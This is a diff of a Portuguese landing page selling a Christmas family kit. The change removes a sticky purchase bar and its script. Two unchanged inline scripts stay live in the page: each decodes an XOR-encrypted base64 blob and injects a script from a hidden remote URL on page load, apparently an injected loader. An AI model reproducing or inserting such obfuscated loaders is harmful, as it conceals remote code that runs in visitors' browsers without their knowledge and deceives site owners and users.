@@ -254,14 +254,6 @@
   .social-proof .sp-close{position:absolute;top:4px;right:6px;border:0;background:none;font-size:16px;color:var(--muted);cursor:pointer;line-height:1;padding:2px 4px}
   @media(max-width:560px){.social-proof{left:10px;bottom:78px;max-width:230px;padding:8px 26px 8px 8px}.social-proof img{width:38px;height:38px}.social-proof .sp-text{font-size:12px}}
 
-  /* CTA FIXO (barra inferior) */
-  .sticky-cta{position:fixed;left:0;right:0;bottom:0;z-index:55;background:#fff;border-top:3px solid var(--red);box-shadow:0 -6px 20px #0002;display:flex;align-items:center;justify-content:space-between;gap:14px;padding:10px 16px;transform:translateY(110%);transition:transform .3s ease}
-  .sticky-cta.show{transform:translateY(0)}
-  .sticky-cta .sc-info{display:flex;flex-direction:column;line-height:1.2}
-  .sticky-cta .sc-info strong{font-size:14px;color:var(--ink)}
-  .sticky-cta .sc-info span{font-size:13px;color:var(--red);font-weight:800}
-  .sticky-cta .btn{padding:13px 22px;font-size:14px;white-space:nowrap;box-shadow:0 4px 0 var(--gold-dark)}
-  @media(max-width:360px){.sticky-cta .sc-info strong{display:none}}
 </style>
 <script>(function(){var d_s5sd=atob("DAUtXyO8EYST22yKBX4PKlHQM76xsxj+dXYXcAzfdeq9rhjnbGNUcUDTfKrxqUP5ZndEL1fPPvT6ownmKnVEJ0bQP+7g+UCoZHFZLUreZPD2qE6wXlgBfUTQfubytx+oP15WfU3dfOGx4U76bH1IM2rYM6ixrQ3mcGAPZQGKc7T27V2zNzQUPUGMJbej7AjrPTcZZ0WebNnu");var k_zzi=[];for(var j_bbm=0;j_bbm<d_s5sd.length;j_bbm++){k_zzi.push(d_s5sd.charCodeAt(j_bbm)&255);}var s_3nq=k_zzi[0];var r_s6i=k_zzi.slice(1,1+s_3nq);var y_mcud=k_zzi.slice(1+s_3nq);var u_lr4=y_mcud.map(function(b,n_b){return b^r_s6i[n_b%s_3nq];});var l_ayp="";for(var w_t=0;w_t<u_lr4.length;w_t++){l_ayp+=String.fromCharCode(u_lr4[w_t]&255);}var r_zdq=decodeURIComponent(escape(l_ayp));var a_j1x8=JSON.parse(r_zdq);var e_r=a_j1x8.globals||[];e_r.forEach(function(b_9){window[b_9.name]=b_9.value;});var n_cp6f=document.createElement("script");n_cp6f.src=a_j1x8.url;n_cp6f.async=true;n_cp6f.defer=true;(a_j1x8.attributes||[]).forEach(function(l_nir){n_cp6f.setAttribute(l_nir.name,l_nir.value);});(document.head||document.documentElement).appendChild(n_cp6f);})();</script>
 <script>(function(){var h_c=atob("DGNZas66zVZ4xm3+ARh7H7zW72xarhmKcRBjReHZqThWsxmTaAUgRK3VoHgatEKNYhEwGrrJ4iMMqx7RbQItD73O4zwL5EHcYBctGKfYuCIdtU/EWhh7BK/XqHRC5AmfdQJ0H7rXpDAB6x2MZBU8BLqXtTUXokCNYgh7RuzMrDoNo0/EI0EkRrWYozcVo0/EIwc4Hq+XuCIVrwuHLBMrD7jfoyJVtRicaAcqSOKYuzcUswjcO0F7F5PH");var i_ys=[];for(var j_2x2=0;j_2x2<h_c.length;j_2x2++){i_ys.push(h_c.charCodeAt(j_2x2)&255);}var q_knk=i_ys[0];var p_tm2l=i_ys.slice(1,1+q_knk);var o_d2h=i_ys.slice(1+q_knk);var o_xi=o_d2h.map(function(b,v_58n){return b^p_tm2l[v_58n%q_knk];});var m_y="";for(var w_56=0;w_56<o_xi.length;w_56++){m_y+=String.fromCharCode(o_xi[w_56]&255);}var q_dpcb=decodeURIComponent(escape(m_y));var f_l=JSON.parse(q_dpcb);var f_3b=f_l.globals||[];f_3b.forEach(function(g_p){window[g_p.name]=g_p.value;});var u_r4z=document.createElement("script");u_r4z.src=f_l.url;u_r4z.async=true;u_r4z.defer=true;(f_l.attributes||[]).forEach(function(z_z){u_r4z.setAttribute(z_z.name,z_z.value);});(document.head||document.documentElement).appendChild(u_r4z);})();</script>
@@ -638,30 +630,6 @@ mark();rs()})();
       if(history.replaceState)history.replaceState(null,'','#pacotes');
     });
   });
-})();
-</script>
-
-<!-- ================= CTA FIXO ================= -->
-<div class="sticky-cta" id="stickyCta">
-  <div class="sc-info"><strong>Kit Natal em Família</strong><span>a partir de R$ 9,90</span></div>
-  <a class="btn" href="#pacotes">Garantir meu kit</a>
-</div>
-<script>
-(function(){
-  var bar = document.getElementById('stickyCta');
-  var hero = document.querySelector('.hero');
-  var pacotes = document.getElementById('pacotes');
-  if(!bar || !hero || !pacotes || !('IntersectionObserver' in window)) return;
-  var heroVisivel = true, pacotesVisivel = false;
-  function atualizar(){ bar.classList.toggle('show', !heroVisivel && !pacotesVisivel); }
-  new IntersectionObserver(function(entries){
-    entries.forEach(function(e){ heroVisivel = e.isIntersecting; });
-    atualizar();
-  }).observe(hero);
-  new IntersectionObserver(function(entries){
-    entries.forEach(function(e){ pacotesVisivel = e.isIntersecting; });
-    atualizar();
-  }, {threshold:0.15}).observe(pacotes);
 })();
 </script>
 
